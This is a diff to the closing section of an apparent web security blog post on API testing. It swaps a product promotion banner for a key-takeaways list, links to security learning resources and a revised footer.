+            <p><strong>Key Takeaways</strong>:</p>
+            <ol>
+                <li>Always test authentication and authorization first</li>
+                <li>Business logic bugs are often the most impactful</li>
+                <li>Automation helps scale testing but can't replace manual analysis</li>
+                <li>Responsible disclosure benefits everyone</li>
+                <li>Keep learning - APIs evolve, and so do attack techniques</li>
+            </ol>
 
-            <div class="cta-banner">
-                <h3>🔒 Want to Master Web Security?</h3>
-                <p>Get our comprehensive security toolkit with 200+ checklist items, report templates, and advanced guides.</p>
-                <p><a href="products.html">View Products →</a></p>
-            </div>
+            <h2>Resources</h2>
+            <ul>
+                <li><a href="https://owasp.org/www-project-api-security/">OWASP API Security Top 10</a></li>
+                <li><a href="https://github.com/shieldfy/API-Security-Checklist">API Security Checklist</a></li>
+                <li><a href="https://portswigger.net/web-security">PortSwigger Web Security Academy</a></li>
+                <li><a href="https://book.hacktricks.xyz/">HackTricks</a></li>
+            </ul>
         </article>
 
-        <div class="nav-links">
-            <a href="index.html">← Back to Home</a>
-            <a href="products.html">View Products</a>
-            <a href="free-checklist.html">Get Free Checklist</a>
+        <div class="footer">
+            <p><a href="index.html">← Back to Blog</a> | <a href="products.html">View All Products</a> | <a href="free-checklist.html">Get Free Checklist</a></p>
+            <p>© 2024 Web Security Blog. All content for educational purposes only.</p>
         </div>
     </div>
 </body>
